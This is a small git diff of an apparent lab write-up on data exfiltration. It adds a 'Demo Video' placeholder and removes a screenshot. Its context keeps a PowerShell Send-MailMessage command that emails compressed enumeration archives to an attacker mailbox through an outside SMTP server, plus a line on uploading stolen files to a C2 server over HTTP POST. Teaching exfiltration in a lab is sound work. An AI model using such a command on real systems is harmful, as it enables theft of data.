@@ -310,12 +310,9 @@ On Windows, send the attachments using Powershell's Send-MailMessage<br>
 ```
 Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "Exfiltrated Archives" -Body "All files attached" -Attachments "C:\temp\archives\enum_out.tar.gz","C:\temp\archives\enum_out_7z.zip","C:\temp\archives\enum_output_pscompress.zip","C:\temp\archives\enum_output.cab" -SmtpServer 10.0.17.39 -Port 25
 ```
-When you receive the data it will look like this<br>
-<img width="340" height="420" alt="image" src="https://github.com/user-attachments/assets/a4faa369-4181-4859-88f7-8bb8598e99ee" />
-
-
 
 ### Demo Video
+* In the process of
 
 ## HTTP
 ### Attackers use POST requests, which are built to send data from a client to a server, to upload large chunks of stolen files or compressed archives to an external C2 server.
